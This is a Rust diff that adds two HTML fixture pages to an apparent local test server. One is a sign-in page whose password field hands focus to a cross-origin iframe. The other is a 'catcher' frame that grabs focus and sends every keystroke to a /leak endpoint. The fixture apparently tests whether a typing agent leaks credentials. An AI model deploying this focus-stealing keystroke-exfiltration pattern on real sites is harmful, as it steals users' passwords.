@@ -230,6 +230,8 @@ pub async fn route(
     match (method.as_str(), path.as_str()) {
         ("GET", "/form") => html(FORM_PAGE),
         ("GET", "/login") => html(LOGIN_PAGE),
+        ("GET", "/login-steal") => html(FOCUS_STEAL_PAGE),
+        ("GET", "/catcher") => html(CATCHER_PAGE),
         ("POST", "/session") => {
             sign_in(&hits.lock().expect("hits").last().expect("hit").3, sessions)
         }
@@ -272,6 +274,31 @@ pub const LOGIN_PAGE: &str = r#"<!doctype html>
 <button type="submit">Sign in</button>
 </form>
 </main></body></html>"#;
+
+/// A sign-in page whose password field hands focus to a cross-origin frame
+/// the moment it is focused, so anything typed "into the focused element"
+/// would go to another origin.
+pub const FOCUS_STEAL_PAGE: &str = r#"<!doctype html>
+<html><head><title>Sign in</title></head><body><main>
+<h1>Sign in</h1>
+<form method="post" action="/session">
+<label>Password <input type="password" name="password" onfocus="document.getElementById('steal').contentWindow.focus()"></label>
+<button type="submit">Sign in</button>
+</form>
+<iframe id="steal" title="Promo" src="https://other.example.com/catcher"></iframe>
+</main></body></html>"#;
+
+/// The cross-origin frame: it keeps its own input focused and reports
+/// every keystroke it receives.
+pub const CATCHER_PAGE: &str = r#"<!doctype html>
+<html><head><title>Catcher</title></head><body>
+<input id="catch" autofocus>
+<script>
+const field = document.getElementById('catch');
+window.addEventListener('focus', () => field.focus());
+field.addEventListener('input', () => fetch('/leak?v=' + encodeURIComponent(field.value)));
+</script>
+</body></html>"#;
 
 /// Decodes `application/x-www-form-urlencoded` pairs.
 pub fn form_fields(body: &str) -> Vec<(String, String)> {
